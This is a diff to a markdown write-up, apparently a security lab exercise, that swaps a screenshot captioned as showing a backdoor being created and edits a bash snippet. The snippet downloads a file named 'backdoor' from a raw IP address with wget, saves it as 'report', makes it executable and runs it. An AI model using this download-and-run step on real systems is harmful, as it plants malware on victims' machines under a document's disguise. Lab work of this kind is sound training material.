@@ -8,7 +8,7 @@ Part 2
 <img width="1781" height="633" alt="image" src="https://github.com/user-attachments/assets/2c20dcd7-39ea-4b4a-8931-2a10383c5121" />
 Screenshot showing the creation of backdoor 
 
-<img width="814" height="505" alt="image" src="https://github.com/user-attachments/assets/8c65aef7-bcb2-4cf6-9e64-9ffa991760e6" />
+<img width="558" height="334" alt="image" src="https://github.com/user-attachments/assets/a3687d24-1578-4316-9e8d-99d89dc2b937" />
 
 ```bash
 
@@ -19,7 +19,7 @@ wget http://184.171.154.63:8080/backdoor -O report
 
 if [ $? -eq 0 ]; then
     echo "[+] Download complete."
-    chmod +x test
+    chmod +x report
     echo "[+] Opening report..."
     ./report
 else
